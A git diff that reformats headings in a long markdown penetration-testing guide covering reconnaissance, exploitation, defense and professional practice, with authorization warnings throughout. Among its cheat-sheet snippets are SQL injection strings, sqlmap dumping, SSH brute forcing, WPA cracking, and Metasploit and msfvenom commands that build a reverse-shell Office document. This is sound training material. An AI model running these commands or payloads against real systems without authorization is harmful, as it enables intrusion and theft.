@@ -1,4 +1,8 @@
-# The Ultimate Cybersecurity Master Guide
+# 🛡️ The Ultimate Cybersecurity Master Guide
+
+<a id="complete-professional-resource-compilation"></a>
+
+**Complete Professional Resource Compilation**
 
 > [!CAUTION]
 > **Authorized use only.** The techniques below are for authorized security
@@ -7,125 +11,104 @@
 > depend on jurisdiction and circumstances. Obtain written authorization and
 > stay within the documented scope. See [LEGAL.md](LEGAL.md).
 
-## Complete Professional Resource Compilation
-
-*Incorporating PNWC Internal Knowledge Base & Guides + 70+ Professional Books*
-
----
-
 **Curated practice and research sources:** [Topic-mapped GitHub security collections](Documentation/awesome-hacking-collections-integration.md) · [CTF/ethical lab pathways](PlayBooks/security-training-lab-pathways.md).
 
 **Foundational computing reference:** [Algorithms & Computational Foundations](Algorithms/README.md) explains Dijkstra/A*, OSPF vs BGP, PageRank, searching, sorting, compression, HTTPS cryptography, anomaly detection and reproducible offline exercises.
 
 **Featured PNWC Field Project:** [Cyberdeck Public Reference](Cyberdeck/README.md) · [Complete Documentation Index](DOCUMENTATION_INDEX.md). The Cyberdeck companion covers a portable, consent-first assessment system but does **not** release the private operator portal.
 
-
-## MASTER TABLE OF CONTENTS
-
-**[PART I: FOUNDATIONS](#part-i-foundations)**
-
-1. [Core Cybersecurity Concepts](#core-cybersecurity-concepts)
-2. [Linux Command Line Mastery](#linux-command-line-mastery)
-3. [Python for Security Professionals](#python-for-security-professionals)
-4. [Bash Scripting for Red Teams](#bash-scripting-for-red-teams)
-
-**[PART II: RECONNAISSANCE & ENUMERATION](#part-ii-reconnaissance--enumeration)**
-
-5. [Information Gathering Techniques](#information-gathering-techniques)
-6. [Network Scanning & Discovery](#network-scanning--discovery)
-7. [Service Enumeration](#service-enumeration)
-8. [Web Application Reconnaissance](#web-application-reconnaissance)
-
-**[PART III: VULNERABILITY ASSESSMENT](#part-iii-vulnerability-assessment)**
-
-9. [Automated Vulnerability Scanning](#automated-vulnerability-scanning)
-10. [Manual Testing Methodologies](#manual-vulnerability-testing)
-11. [Web Application Vulnerabilities](#web-application-vulnerabilities)
-
-**[PART IV: EXPLOITATION](#part-iv-exploitation)**
-
-12. [Metasploit Framework Mastery](#metasploit-framework-mastery)
-13. [Buffer Overflow Exploitation](#buffer-overflow-exploitation)
-14. [Web Exploitation Techniques](#sql-injection-testing)
-15. [Password Attacks](#password-attacks)
-16. [Client-Side Exploitation](#client-side-exploitation)
-
-**[PART V: POST-EXPLOITATION](#part-v-post-exploitation)**
-
-17. [Privilege Escalation](#privilege-escalation)
-18. [Lateral Movement](#lateral-movement)
-19. [Persistence Mechanisms](#persistence-mechanisms-detection-and-response)
-20. [Data Exfiltration](#dns-data-exfiltration-detection)
-21. [C2 Frameworks & Tradecraft](Tradecraft/c2-frameworks.md)
-22. [AV/EDR Evasion - Detection & Defense](Tradecraft/av-edr-evasion.md)
-23. [Living Off the Land (LOLBins/LOLBAs)](Tradecraft/lolbins-lolbas.md)
-24. [Audit Log Protection and Incident Response](#audit-log-protection-and-incident-response)
-
-**[PART VI: ADVANCED TOPICS](#part-vi-advanced-topics)**
-
-25. [Active Directory Attacks](#active-directory-attacks)
-26. [Active Directory - Attacks & Defense](Tradecraft/active-directory.md)
-27. [Cloud Security & Exploitation](#cloud-security--exploitation)
-28. [Mobile Device Security](#mobile-device-security)
-29. [IoT & Hardware Hacking](#iot--hardware-hacking)
-30. [Wireless Network Security](#wireless-network-security)
-
-**[PART VII: DEFENSIVE SECURITY](#part-vii-defensive-security)**
-
-31. [Network Security Architecture](#complete-network-hardening)
-32. [Firewall Configuration](#firewall-configuration)
-33. [Intrusion Detection Systems](#intrusion-detection-with-snort)
-34. [Security Monitoring & SIEM](#security-monitoring-with-ossec--wazuh)
-35. [Incident Response](#incident-response)
-36. [Network Detection & Packet Analysis](Tradecraft/network-detection.md)
-
-**[PART VIII: SPECIALIZED SKILLS](#part-viii-specialized-skills)**
-
-37. [Malware Analysis](#malware-types--detection)
-38. [Digital Forensics](#digital-forensics)
-39. [Reverse Engineering](#reverse-engineering)
-40. [Social Engineering](#social-engineering-defense)
-
-**[PART IX: AUTOMATION & TOOLING](#part-ix-automation--tooling)**
-
-41. [Python Automation Scripts](#python-automation-scripts)
-42. [Custom Tool Development](#custom-tool-development)
-43. [CI/CD for Security](#cicd-for-security)
-
-**[PART X: PROFESSIONAL PRACTICE](#part-x-professional-practice)**
-
-44. [Penetration Testing Methodology](#penetration-testing-methodology)
-45. [Report Writing](#report-writing)
-46. [Legal & Ethical Considerations](#legal--ethical-considerations)
-
-**[Current companion modules (November 2026)](#current-companion-modules-november-2026)**
-
-**[PART XI: TRADECRAFT REFERENCE](#part-xi-tradecraft-reference)**
-
-47. [Tradecraft Overview](Tradecraft/README.md)
-48. [C2 Frameworks](Tradecraft/c2-frameworks.md)
-49. [AV/EDR Evasion - Detection & Defense](Tradecraft/av-edr-evasion.md)
-50. [Living Off the Land](Tradecraft/lolbins-lolbas.md)
-51. [OSINT & Threat Intelligence](Tradecraft/osint-threat-intel.md)
-52. [Network Detection & Packet Analysis](Tradecraft/network-detection.md)
-53. [Active Directory - Attacks & Defense](Tradecraft/active-directory.md)
-
----
-
 ## 🎯 Purpose
+
 The foundational, book-derived technical reference - key takeaways from 70+ professional security books condensed into a single full-lifecycle guide (foundations through exploitation through defense). Unlike [ENHANCED_MASTER_GUIDE.md](ENHANCED_MASTER_GUIDE.md), this file contains no PNWC-specific operational/internal-KB content - it's the "textbook" layer, not the "field experience" layer.
 
+*Incorporating PNWC Internal Knowledge Base & Guides + 70+ Professional Books*
+
 ## ⚙️ Function
+
 11 parts covering the complete pentest lifecycle: Foundations, Recon/Enumeration, Vulnerability Assessment, Exploitation, Post-Exploitation, Advanced Topics (AD, cloud, mobile, IoT, wireless), Defensive Security, Specialized Skills (malware/forensics/RE/social engineering), Automation/Tooling, Professional Practice, and a Tradecraft Reference part that links out to the dedicated [Tradecraft/](Tradecraft/README.md) folder for the deepest offensive-tradecraft material (C2, evasion, LOLBins, AD attacks - kept in their own folder rather than duplicated here). Differs from [SPECIALIZED_TOPICS_GUIDE.md](SPECIALIZED_TOPICS_GUIDE.md), which covers emerging/niche domains (AI security, hardware hacking, SDR, space security) not covered in this core lifecycle guide.
 
 ## 🏆 Goal
+
 A reader can execute a complete penetration test - from reconnaissance through reporting - using this file as the map and following its **Canonical reference** links to the maintained topic guides and playbooks, escalating to ENHANCED_MASTER_GUIDE.md or Tradecraft/ when they need PNWC-specific operational context or deep offensive tradecraft.
 
 ## 📋 When To Use
+
 As the primary technical reference during an engagement, when studying for OSCP/CEH/GPEN, or as the first stop before consulting the more specialized guides.
 
+<a id="master-table-of-contents"></a>
+<a id="table-of-contents"></a>
+## 📑 Table Of Contents
 
-## Current Companion Modules (November 2026)
+- [Current Companion Modules (November 2026)](#-current-companion-modules-november-2026)
+- [Part I: Foundations](#-part-i-foundations)
+  - [Core Cybersecurity Concepts](#core-cybersecurity-concepts)
+  - [Linux Command Line Mastery](#linux-command-line-mastery)
+  - [Python For Security Professionals](#python-for-security-professionals)
+  - [Bash Scripting For Red Teams](#bash-scripting-for-red-teams)
+- [Part II: Reconnaissance & Enumeration](#-part-ii-reconnaissance--enumeration)
+  - [Information Gathering Techniques](#information-gathering-techniques)
+  - [Network Scanning & Discovery](#network-scanning--discovery)
+  - [Service Enumeration](#service-enumeration)
+  - [Web Application Reconnaissance](#web-application-reconnaissance)
+- [Part III: Vulnerability Assessment](#-part-iii-vulnerability-assessment)
+  - [Automated Vulnerability Scanning](#automated-vulnerability-scanning)
+  - [Manual Vulnerability Testing](#manual-vulnerability-testing)
+    - [SQL Injection Testing](#sql-injection-testing)
+  - [Web Application Vulnerabilities](#web-application-vulnerabilities)
+- [Part IV: Exploitation](#️-part-iv-exploitation)
+  - [Metasploit Framework Mastery](#metasploit-framework-mastery)
+  - [Buffer Overflow Exploitation](#buffer-overflow-exploitation)
+  - [Password Attacks](#password-attacks)
+  - [Client-Side Exploitation](#client-side-exploitation)
+- [Part V: Post-Exploitation](#️-part-v-post-exploitation)
+  - [Privilege Escalation](#privilege-escalation)
+  - [Lateral Movement](#lateral-movement)
+  - [Persistence Mechanisms: Detection & Response](#persistence-mechanisms-detection--response)
+  - [DNS Data-Exfiltration Detection](#dns-data-exfiltration-detection)
+  - [Audit Log Protection & Incident Response](#audit-log-protection--incident-response)
+  - [C2 Frameworks & Tradecraft](Tradecraft/c2-frameworks.md)
+  - [AV/EDR Evasion - Detection & Defense](Tradecraft/av-edr-evasion.md)
+  - [Living Off the Land (LOLBins/LOLBAs)](Tradecraft/lolbins-lolbas.md)
+- [Part VI: Advanced Topics](#️-part-vi-advanced-topics)
+  - [Active Directory Attacks](#active-directory-attacks)
+  - [Cloud Security & Exploitation](#cloud-security--exploitation)
+  - [Mobile Device Security](#mobile-device-security)
+  - [IoT & Hardware Hacking](#iot--hardware-hacking)
+  - [Wireless Network Security](#wireless-network-security)
+  - [Active Directory - Attacks & Defense](Tradecraft/active-directory.md)
+- [Part VII: Defensive Security](#️-part-vii-defensive-security)
+  - [Complete Network Hardening](#complete-network-hardening)
+  - [Firewall Configuration](#firewall-configuration)
+  - [Intrusion Detection With Snort](#intrusion-detection-with-snort)
+  - [Security Monitoring With OSSEC / Wazuh](#security-monitoring-with-ossec--wazuh)
+  - [Incident Response](#incident-response)
+  - [Network Detection & Packet Analysis](Tradecraft/network-detection.md)
+- [Part VIII: Specialized Skills](#️-part-viii-specialized-skills)
+  - [Malware Types & Detection](#malware-types--detection)
+  - [Digital Forensics](#digital-forensics)
+  - [Reverse Engineering](#reverse-engineering)
+  - [Social Engineering Defense](#social-engineering-defense)
+- [Part IX: Automation & Tooling](#️-part-ix-automation--tooling)
+  - [Python Automation Scripts](#python-automation-scripts)
+  - [Custom Tool Development](#custom-tool-development)
+  - [CI/CD For Security](#cicd-for-security)
+- [Part X: Professional Practice](#️-part-x-professional-practice)
+  - [Penetration Testing Methodology](#penetration-testing-methodology)
+  - [Report Writing](#report-writing)
+  - [Legal & Ethical Considerations](#legal--ethical-considerations)
+- [Part XI: Tradecraft Reference](#-part-xi-tradecraft-reference)
+  - [Tradecraft Overview](Tradecraft/README.md)
+  - [C2 Frameworks](Tradecraft/c2-frameworks.md)
+  - [AV/EDR Evasion - Detection & Defense](Tradecraft/av-edr-evasion.md)
+  - [Living Off the Land](Tradecraft/lolbins-lolbas.md)
+  - [OSINT & Threat Intelligence](Tradecraft/osint-threat-intel.md)
+  - [Network Detection & Packet Analysis](Tradecraft/network-detection.md)
+  - [Active Directory - Attacks & Defense](Tradecraft/active-directory.md)
+- [Appendices](#-appendices)
+- [See Also](#-see-also)
+
+<a id="current-companion-modules-november-2026"></a>
+## 💻 Current Companion Modules (November 2026)
 
 The eleven foundational parts above remain the **core learning sequence**. The repository also contains maintained, hands-on modules that extend this overview. Use the links below for current procedures, compatibility caveats, evidence handling, and platform-specific setup; this master guide is an orientation document, not a substitute for validating commands against the target system.
 
@@ -147,16 +130,17 @@ The eleven foundational parts above remain the **core learning sequence**. The r
 
 **Maintenance note (November 2, 2026):** This companion-module index was reconciled with the repository's current guide paths. Earlier command examples elsewhere in this long-form master document should still be checked against the relevant maintained topic page and current upstream documentation before use.
 
-# PART I: FOUNDATIONS
+<a id="part-i-foundations"></a>
+## 📖 Part I: Foundations
 
-## Core Cybersecurity Concepts
+### Core Cybersecurity Concepts
 
-### CIA Triad
+#### CIA Triad
 **Confidentiality** - Data accessible only to authorized parties  
 **Integrity** - Data remains unaltered and trustworthy  
 **Availability** - Systems and data accessible when needed
 
-### Defense in Depth
+#### Defense In Depth
 Multiple layers of security controls:
 1. Physical security
 2. Network security
@@ -164,7 +148,7 @@ Multiple layers of security controls:
 4. Application security
 5. Data security
 
-### Attack Lifecycle (Cyber Kill Chain)
+#### Attack Lifecycle (Cyber Kill Chain)
 1. **Reconnaissance** - Information gathering
 2. **Weaponization** - Creating exploit payload
 3. **Delivery** - Transmitting weapon to target
@@ -175,11 +159,11 @@ Multiple layers of security controls:
 
 ---
 
-## Linux Command Line Mastery
+### Linux Command Line Mastery
 
-### Essential Linux Commands for Security
+#### Essential Linux Commands For Security
 
-#### File System Navigation
+##### File System Navigation
 ```bash
 # Navigation
 pwd                    # Print working directory
@@ -216,7 +200,7 @@ gzip file.txt                       # Compress file
 gunzip file.txt.gz                  # Decompress file
 ```
 
-#### Process Management
+##### Process Management
 ```bash
 # Process Viewing
 ps aux                # All running processes
@@ -239,7 +223,7 @@ bg %1                 # Send job 1 to background
 nohup command &       # Run immune to hangups
 ```
 
-#### Network Commands
+##### Network Commands
 ```bash
 # Network Information
 ip addr show          # Show IP addresses
@@ -265,7 +249,7 @@ tcpdump port 80       # Capture port 80
 tcpdump host 192.168.1.100  # Capture specific host
 ```
 
-#### User & Permission Management
+##### User & Permission Management
 ```bash
 # User Information
 whoami                # Current user
@@ -289,9 +273,9 @@ find / -writable -type d 2>/dev/null  # Writable directories
 getcap -r / 2>/dev/null  # Find capabilities
 ```
 
-### Advanced Linux for Security
+#### Advanced Linux For Security
 
-#### Process & System Analysis
+##### Process & System Analysis
 ```bash
 # System Information
 uname -a              # Kernel info
@@ -318,7 +302,7 @@ systemctl list-units --type=service  # List services
 journalctl -u service     # Service logs
 ```
 
-#### Log Analysis
+##### Log Analysis
 ```bash
 # Common Log Locations
 /var/log/auth.log         # Authentication logs
@@ -349,7 +333,7 @@ tail -f /var/log/syslog | grep --line-buffered "ERROR"
 
 ---
 
-## Python for Security Professionals
+### Python For Security Professionals
 
 > [!NOTE]
 > **Safety reference:** for authorized validation boundaries and response practices, see
@@ -360,9 +344,9 @@ tail -f /var/log/syslog | grep --line-buffered "ERROR"
 > debuggers, fuzzing, IDAPython, PyEMU, and short socket/HTTP/subprocess patterns), continue with the
 > [Python Pen Testing Cheat Sheet](Documentation/python.md#python-pen-testing-cheat-sheet).
 
-### Python Basics for Security
+#### Python Basics For Security
 
-#### Essential Python Constructs
+##### Essential Python Constructs
 ```python
 #!/usr/bin/env python3
 
@@ -394,7 +378,7 @@ for key, value in host_info.items():
 open_ports = [p for p in range(1, 1001) if check_port(p)]
 ```
 
-#### File Operations
+##### File Operations
 ```python
 # Reading files
 with open('passwords.txt', 'r') as f:
@@ -423,9 +407,9 @@ with open('output.json', 'w') as f:
     json.dump(data, f, indent=4)
 ```
 
-### Network Programming
+#### Network Programming
 
-#### Socket Programming
+##### Socket Programming
 ```python
 import socket
 
@@ -483,7 +467,7 @@ def port_scanner(target, ports):
 
 ---
 
-## Bash Scripting for Red Teams
+### Bash Scripting For Red Teams
 
 > [!NOTE]
 > **Safety reference:** for authorized validation boundaries and response practices, see
@@ -497,15 +481,14 @@ The cheat sheet has tested, quoted versions of each pattern, including [position
 
 [Return to Table of Contents](#master-table-of-contents)
 
----
+<a id="part-ii-reconnaissance--enumeration"></a>
+## 🔍 Part II: Reconnaissance & Enumeration
 
-# PART II: RECONNAISSANCE & ENUMERATION
+### Information Gathering Techniques
 
-## Information Gathering Techniques
+#### Passive Reconnaissance
 
-### Passive Reconnaissance
-
-#### OSINT (Open Source Intelligence)
+##### OSINT (Open Source Intelligence)
 ```bash
 # Domain enumeration
 whois domain.com
@@ -533,9 +516,9 @@ site:domain.com inurl:admin
 
 ---
 
-## Network Scanning & Discovery
+### Network Scanning & Discovery
 
-### Host Discovery with Nmap
+#### Host Discovery With Nmap
 ```bash
 # Ping sweep
 nmap -sn 192.168.1.0/24
@@ -550,7 +533,7 @@ nmap -Pn 192.168.1.100
 nmap -PS22,80,443 192.168.1.0/24
 ```
 
-### Port Scanning
+#### Port Scanning
 ```bash
 # Quick scan (top 100 ports)
 nmap --top-ports 100 192.168.1.100
@@ -578,9 +561,9 @@ nmap -A 192.168.1.100
 
 ---
 
-## Service Enumeration
+### Service Enumeration
 
-### SMB Enumeration (Port 445/139)
+#### SMB Enumeration (Port 445/139)
 ```bash
 # Nmap SMB scripts
 nmap --script smb-enum-shares,smb-enum-users 192.168.1.100
@@ -598,14 +581,14 @@ smbclient //192.168.1.100/share -U username
 
 ---
 
-## Web Application Reconnaissance
+### Web Application Reconnaissance
 
 > [!NOTE]
 > **Canonical reference:** the dedicated web section is
 > [WebAppSecurity/](WebAppSecurity/README.md) - OWASP Top 10 deep-dive and a full
 > testing methodology. This section is a summary.
 
-### Directory & File Enumeration
+#### Directory & File Enumeration
 ```bash
 # Gobuster
 gobuster dir -u http://example.test -w /usr/share/wordlists/dirb/common.txt
@@ -622,13 +605,12 @@ ffuf -u http://example.test/FUZZ -w wordlist.txt -mc 200,301,302
 
 [Return to Table of Contents](#master-table-of-contents)
 
----
+<a id="part-iii-vulnerability-assessment"></a>
+## 🎯 Part III: Vulnerability Assessment
 
-# PART III: VULNERABILITY ASSESSMENT
+### Automated Vulnerability Scanning
 
-## Automated Vulnerability Scanning
-
-### Nikto Web Scanner
+#### Nikto Web Scanner
 ```bash
 # Basic scan
 nikto -h http://example.test
@@ -647,9 +629,9 @@ nikto -h http://example.test -useproxy http://127.0.0.1:8080
 
 ---
 
-## Manual Vulnerability Testing
+### Manual Vulnerability Testing
 
-### SQL Injection Testing
+#### SQL Injection Testing
 ```bash
 # Basic test payloads
 ' OR '1'='1
@@ -671,9 +653,9 @@ sqlmap -u "http://example.test/page?id=1" -D database --tables
 
 ---
 
-## Web Application Vulnerabilities
+### Web Application Vulnerabilities
 
-### Common Web Vulnerabilities
+#### Common Web Vulnerabilities
 - SQL Injection
 - Cross-Site Scripting (XSS)
 - Cross-Site Request Forgery (CSRF)
@@ -689,11 +671,10 @@ sqlmap -u "http://example.test/page?id=1" -D database --tables
 
 [Return to Table of Contents](#master-table-of-contents)
 
----
+<a id="part-iv-exploitation"></a>
+## ⚔️ Part IV: Exploitation
 
-# PART IV: EXPLOITATION
-
-## Metasploit Framework Mastery
+### Metasploit Framework Mastery
 
 > [!NOTE]
 > **Canonical reference:** the [Metasploit Framework guide](Tradecraft/metasploit-framework-guide.md) is the repository's
@@ -703,7 +684,7 @@ sqlmap -u "http://example.test/page?id=1" -D database --tables
 > For defender monitoring and cleanup, see
 > [Metasploit and Remote Administration Tools](advanced_techniques_supplement.md#metasploit-and-remote-administration-tools).
 
-### Basic Metasploit Usage
+#### Basic Metasploit Usage
 ```bash
 # Start Metasploit
 msfconsole
@@ -726,7 +707,7 @@ set PAYLOAD windows/x64/meterpreter/reverse_tcp
 exploit
 ```
 
-### Advanced Session Management
+#### Advanced Session Management
 ```bash
 # Route through compromised host (the legacy `run autoroute` Meterpreter script is deprecated;
 # use the post module instead)
@@ -745,7 +726,7 @@ run -j
 
 ---
 
-## Buffer Overflow Exploitation
+### Buffer Overflow Exploitation
 
 > [!NOTE]
 > **Scope:** this repository does not include an in-depth exploit-development guide; this outline is a
@@ -753,7 +734,7 @@ run -j
 > (bounded APIs, compiler hardening, sanitizers and fuzzing, release mitigation checklist) is in
 > [Memory Safety and Secure Builds](advanced_techniques_part2.md#memory-safety-and-secure-builds).
 
-### Stack Buffer Overflow Basics
+#### Stack Buffer Overflow Basics
 1. Fuzzing to find crash
 2. Controlling EIP
 3. Finding bad characters
@@ -767,9 +748,9 @@ These steps describe the classic 32-bit x86 stack overflow against a lab binary 
 
 ---
 
-## Password Attacks
+### Password Attacks
 
-### Password Cracking Tools
+#### Password Cracking Tools
 ```bash
 # John the Ripper
 john --wordlist=rockyou.txt hashes.txt
@@ -785,9 +766,9 @@ hydra -l admin -P passwords.txt ssh://192.168.1.100
 
 ---
 
-## Client-Side Exploitation
+### Client-Side Exploitation
 
-### Malicious Document Generation
+#### Malicious Document Generation
 ```bash
 # Generate malicious Office document
 msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.10 LPORT=4444 -f vba
@@ -798,13 +779,12 @@ beef-xss
 
 [Return to Table of Contents](#master-table-of-contents)
 
----
+<a id="part-v-post-exploitation"></a>
+## ⚔️ Part V: Post-Exploitation
 
-# PART V: POST-EXPLOITATION
+### Privilege Escalation
 
-## Privilege Escalation
-
-### Linux Privilege Escalation
+#### Linux Privilege Escalation
 ```bash
 # Check sudo permissions
 sudo -l
@@ -820,7 +800,7 @@ ls -la /etc/cron.*
 ./linpeas.sh
 ```
 
-### Windows Privilege Escalation
+#### Windows Privilege Escalation
 ```bash
 # Check privileges
 whoami /priv
@@ -836,9 +816,9 @@ winpeas.exe
 
 ---
 
-## Lateral Movement
+### Lateral Movement
 
-### Techniques
+#### Techniques
 - Pass-the-Hash
 - Pass-the-Ticket
 - Overpass-the-Hash
@@ -856,7 +836,8 @@ winpeas.exe
 
 ---
 
-## Persistence Mechanisms: Detection and Response
+<a id="persistence-mechanisms-detection-and-response"></a>
+### Persistence Mechanisms: Detection & Response
 
 Persistence is a technique defenders should be able to identify and remove. The table below describes common evidence sources; it does not create or install persistence.
 
@@ -885,7 +866,7 @@ Do not use commands that create a backdoor, scheduled task, registry autorun, se
 
 ---
 
-## DNS Data-Exfiltration Detection
+### DNS Data-Exfiltration Detection
 
 DNS logs can help identify covert data transfer, but a single long or unusual query is not proof of exfiltration. Investigate patterns across source host, resolver, domain, time, and endpoint telemetry.
 
@@ -909,7 +890,8 @@ In an isolated training exercise, use synthetic DNS log rows rather than sending
 
 ---
 
-## Audit Log Protection and Incident Response
+<a id="audit-log-protection-and-incident-response"></a>
+### Audit Log Protection & Incident Response
 
 Operational systems should preserve audit evidence. Restrict log-administration rights, forward important events to a separately administered collector, monitor changes to logging configuration, and retain records according to policy.
 
@@ -917,13 +899,12 @@ For an authorized disposable lab reset, restore a clean VM snapshot or rebuild t
 
 [Return to Table of Contents](#master-table-of-contents)
 
----
+<a id="part-vi-advanced-topics"></a>
+## 🗂️ Part VI: Advanced Topics
 
-# PART VI: ADVANCED TOPICS
+### Active Directory Attacks
 
-## Active Directory Attacks
-
-### Active Directory Enumeration
+#### Active Directory Enumeration
 ```bash
 # BloodHound collector (bloodhound-python = legacy BloodHound format; for BloodHound CE,
 # which is what Kali's `bloodhound` package now installs, use bloodhound-ce-python with the same flags)
@@ -947,14 +928,14 @@ net group /domain
 
 ---
 
-## Cloud Security & Exploitation
+### Cloud Security & Exploitation
 
 > [!NOTE]
 > **Canonical reference:** the dedicated [Cloud/](Cloud/README.md) section covers
 > AWS, Azure/Entra ID, and GCP in depth (misconfigurations, attack surface,
 > hardening). This section is a summary.
 
-### AWS Enumeration
+#### AWS Enumeration
 ```bash
 # List S3 buckets
 aws s3 ls
@@ -970,7 +951,7 @@ aws ec2 describe-instances
 
 ---
 
-## Mobile Device Security
+### Mobile Device Security
 
 Mobile app assessment runs on a controlled test device or emulator, in roughly the OWASP MASTG order: reconnaissance of the app package, static analysis (for Android, `apktool` decodes resources and smali and `jadx` decompiles to Java), dynamic analysis with ADB and instrumentation such as objection, and HTTPS proxying within the written scope. `adb devices -l` and `adb shell` work on any authorized device with USB debugging enabled. An app's private data under `/data/data/<package>/` is not readable from a normal shell: it needs root or `run-as` on a debuggable test build.
 
@@ -982,7 +963,7 @@ The [Mobile/](Mobile/README.md) section holds the toolchain, [ADB basics](Mobile
 
 ---
 
-## IoT & Hardware Hacking
+### IoT & Hardware Hacking
 
 Firmware analysis starts from an authorized dump, such as an SPI flash read with `flashrom` (read at least twice with matching hashes) or a vendor update image. Offline triage then runs a Binwalk signature scan (`binwalk firmware.bin`), extraction (`binwalk -e firmware.bin`), a string and file-system review (for example `strings firmware.bin | grep -i password`), and disassembly in Ghidra. A signature match is a hypothesis, Binwalk options differ between the 2.x releases and the v3 Rust rewrite, and any credential found is sensitive evidence to redact in reports.
 
@@ -994,9 +975,9 @@ Firmware analysis starts from an authorized dump, such as an SPI flash read with
 
 ---
 
-## Wireless Network Security
+### Wireless Network Security
 
-### WiFi Attacks
+#### WiFi Attacks
 ```bash
 # Monitor mode
 airmon-ng start wlan0
@@ -1013,13 +994,12 @@ aircrack-ng -w rockyou.txt capture-01.cap
 
 [Return to Table of Contents](#master-table-of-contents)
 
----
+<a id="part-vii-defensive-security"></a>
+## 🛡️ Part VII: Defensive Security
 
-# PART VII: DEFENSIVE SECURITY
+### Complete Network Hardening
 
-## Complete Network Hardening
-
-### VPN Setup - WireGuard
+#### VPN Setup - WireGuard
 ```bash
 # Install WireGuard
 apt-get install wireguard
@@ -1035,9 +1015,9 @@ wg-quick up wg0
 
 ---
 
-## Firewall Configuration
+### Firewall Configuration
 
-### iptables Basics
+#### iptables Basics
 ```bash
 # View rules
 iptables -L -v -n
@@ -1057,7 +1037,7 @@ iptables-save > /etc/iptables/rules.v4
 
 ---
 
-## Intrusion Detection with Snort
+### Intrusion Detection With Snort
 
 ```bash
 # Install Snort (Kali's `snort` package is Snort 3.x)
@@ -1074,7 +1054,7 @@ snort -c /etc/snort/snort.lua -i eth0 -A alert_fast
 
 ---
 
-## Security Monitoring with OSSEC / Wazuh
+### Security Monitoring With OSSEC / Wazuh
 
 OSSEC is the original open-source host-based IDS project and still publishes releases (for example, ossec-hids 4.5.0 in November 2026). **Wazuh is a separately developed fork** — same core detection lineage (file integrity monitoring, log analysis, rootkit detection), plus a modern web UI, agent management, and compliance dashboards that plain OSSEC does not provide.
 
@@ -1096,9 +1076,9 @@ If you specifically need vanilla OSSEC (e.g. an existing OSSEC deployment you're
 
 ---
 
-## Incident Response
+### Incident Response
 
-### Incident Response Process
+#### Incident Response Process
 1. **Preparation** - Have IR plan ready
 2. **Identification** - Detect and confirm incident
 3. **Containment** - Limit damage
@@ -1108,13 +1088,12 @@ If you specifically need vanilla OSSEC (e.g. an existing OSSEC deployment you're
 
 [Return to Table of Contents](#master-table-of-contents)
 
----
+<a id="part-viii-specialized-skills"></a>
+## 🗂️ Part VIII: Specialized Skills
 
-# PART VIII: SPECIALIZED SKILLS
+### Malware Types & Detection
 
-## Malware Types & Detection
-
-### Common Malware Categories
+#### Common Malware Categories
 - **Virus** - Replicates by modifying programs
 - **Worm** - Self-replicating network spreader
 - **Trojan** - Disguised malicious software
@@ -1133,9 +1112,9 @@ If you specifically need vanilla OSSEC (e.g. an existing OSSEC deployment you're
 
 ---
 
-## Digital Forensics
+### Digital Forensics
 
-### Forensic Data Acquisition
+#### Forensic Data Acquisition
 
 Acquire media only under documented authority and chain of custody. A live source can change during acquisition, so prefer an approved, powered-down source and a validated hardware write blocker when practical. Record the source make/model, serial number, capacity, condition, acquisition time, operator, tool/version, and any limitations.
 
@@ -1161,9 +1140,9 @@ flowchart LR
 
 ---
 
-## Reverse Engineering
+### Reverse Engineering
 
-### Disassembly Tools
+#### Disassembly Tools
 - Ghidra
 - IDA Pro
 - radare2
@@ -1174,9 +1153,9 @@ flowchart LR
 
 ---
 
-## Social Engineering Defense
+### Social Engineering Defense
 
-### Common Social Engineering Tactics
+#### Common Social Engineering Tactics
 - **Pretexting** - Fabricated scenarios
 - **Baiting** - Enticing offers
 - **Quid Pro Quo** - Service exchange
@@ -1186,15 +1165,14 @@ flowchart LR
 
 [Return to Table of Contents](#master-table-of-contents)
 
----
+<a id="part-ix-automation--tooling"></a>
+## 🛠️ Part IX: Automation & Tooling
 
-# PART IX: AUTOMATION & TOOLING
-
-## Python Automation Scripts
+### Python Automation Scripts
 
 For Python fundamentals see [Python for Security Professionals](#python-for-security-professionals); for advanced security Python see the [Python Pen Testing Cheat Sheet](Documentation/python.md#python-pen-testing-cheat-sheet).
 
-### File System Automation
+#### File System Automation
 ```python
 import os
 import shutil
@@ -1214,9 +1192,9 @@ def organize_files(directory):
 
 ---
 
-## Custom Tool Development
+### Custom Tool Development
 
-### Creating Security Tools
+#### Creating Security Tools
 - Identify need/gap in existing tools
 - Design tool architecture
 - Implement core functionality
@@ -1229,9 +1207,9 @@ def organize_files(directory):
 
 ---
 
-## CI/CD for Security
+### CI/CD For Security
 
-### Security in DevOps Pipeline
+#### Security In DevOps Pipeline
 - Static Application Security Testing (SAST)
 - Dynamic Application Security Testing (DAST)
 - Software Composition Analysis (SCA)
@@ -1243,11 +1221,10 @@ def organize_files(directory):
 
 [Return to Table of Contents](#master-table-of-contents)
 
----
+<a id="part-x-professional-practice"></a>
+## 🏋️ Part X: Professional Practice
 
-# PART X: PROFESSIONAL PRACTICE
-
-## Penetration Testing Methodology
+### Penetration Testing Methodology
 
 > [!NOTE]
 > **Canonical operational procedure:** this section is the repository's methodology summary hub.
@@ -1259,7 +1236,7 @@ def organize_files(directory):
 > (workflow stages and source-backed procedures). The authorization-first lifecycle diagram is in
 > [Ethical Hacking Phases](cybersecurity_cliff_notes.md#ethical-hacking-phases).
 
-### Pre-Engagement Phase
+#### Pre-Engagement Phase
 1. **Objectives** - Define what is being tested and what question the client needs answered
 2. **Scope Definition** - Define targets and boundaries: IP ranges, domains, and systems explicitly in and out of scope
 3. **Rules of Engagement** - Establish testing parameters: testing windows and blackout periods, client contacts, permitted methods and constraints, and stop conditions
@@ -1268,7 +1245,7 @@ def organize_files(directory):
 
 A prior approval does not automatically authorize new targets, new methods, or retesting; obtain renewed written approval for each. See [Section 1: Pre-Engagement Checklist](PlayBooks/NetworkAuditPlayBook.md#section-1-pre-engagement-checklist).
 
-### Testing Phases
+#### Testing Phases
 1. **Information Gathering** - OSINT and reconnaissance: passive collection first, then approved active reconnaissance such as DNS enumeration and subdomain discovery; social media profiling only when explicitly in scope
 2. **Threat Modeling** - Identify the assets that matter most, determine realistic threats, assess known or suspected vulnerabilities, and prioritize risks so test order and depth follow business risk rather than tool output ([threat modeling](PlayBooks/NetworkAuditPlayBook.md#threat-modeling-before-active-testing))
 3. **Vulnerability Assessment** - Identify weaknesses with automated scanners (for example OpenVAS/Greenbone Community Edition or Nessus) plus manual checks and configuration review; tool output is evidence to validate, not a verdict by itself
